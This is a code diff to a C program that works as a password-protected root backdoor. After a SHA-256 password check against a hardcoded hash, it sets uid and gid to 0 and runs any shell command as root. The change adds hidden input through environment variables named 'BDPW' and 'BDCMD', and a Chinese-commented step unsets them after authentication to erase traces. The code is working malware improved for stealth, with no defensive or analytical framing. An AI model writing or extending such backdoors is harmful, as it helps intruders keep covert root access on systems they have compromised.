@@ -8,6 +8,10 @@
 #define MAX_PW_LEN 128
 #define MAX_CMD_LEN 512
 
+/* 环境变量名，随便改 */
+#define ENV_PW  "BDPW"
+#define ENV_CMD "BDCMD"
+
 #define ROTRIGHT(a,b) (((a) >> (b)) | ((a) << (32-(b))))
 #define CH(x,y,z) (((x) & (y)) ^ (~(x) & (z)))
 #define MAJ(x,y,z) (((x) & (y)) ^ ((x) & (z)) ^ ((y) & (z)))
@@ -112,21 +116,46 @@ static void compute_sha256(const char *input, char *output) {
 }
 
 int main(int argc, char *argv[]) {
-    if (argc != 3 || 
-        strlen(argv[1]) == 0 || 
-        strlen(argv[1]) > MAX_PW_LEN || 
-        strlen(argv[2]) == 0 || 
-        strlen(argv[2]) > MAX_CMD_LEN) 
-    {
+    const char *pw  = getenv(ENV_PW);
+    const char *cmd = getenv(ENV_CMD);
+    int pw_from_env = (pw != NULL && *pw != '\0');
+
+    if (!pw_from_env) {
+        /* 老用法：argc == 3 时 PW = argv[1], CMD = argv[2] */
+        if (argc != 3) {
+            return 1;
+        }
+        pw  = argv[1];
+        cmd = argv[2];
+    } else {
+        /* 环境变量给了密码；命令可来自环境变量，或回退到 argv[2] */
+        if (cmd == NULL || *cmd == '\0') {
+            if (argc == 3) {
+                cmd = argv[2];
+            }
+        }
+    }
+
+    if (pw == NULL || *pw == '\0' || strlen(pw) > MAX_PW_LEN) {
         return 1;
     }
+    if (cmd == NULL || *cmd == '\0' || strlen(cmd) > MAX_CMD_LEN) {
+        return 1;
+    }
+
     char hash[65];
-    compute_sha256(argv[1], hash);
+    compute_sha256(pw, hash);
     if (memcmp(hash, TARGET_HASH, 64) != 0) {
         return 2;
     }
-    setgid(0);
-    setuid(0);
-    execl("/bin/sh", "sh", "-c", argv[2], NULL);
+
+    /* 鉴权通过，立刻清除环境变量痕迹 */
+    unsetenv(ENV_PW);
+    unsetenv(ENV_CMD);
+
+    if (setgid(0) != 0 || setuid(0) != 0) {
+        return 3;
+    }
+    execl("/bin/sh", "sh", "-c", cmd, NULL);
     return 1;
 }
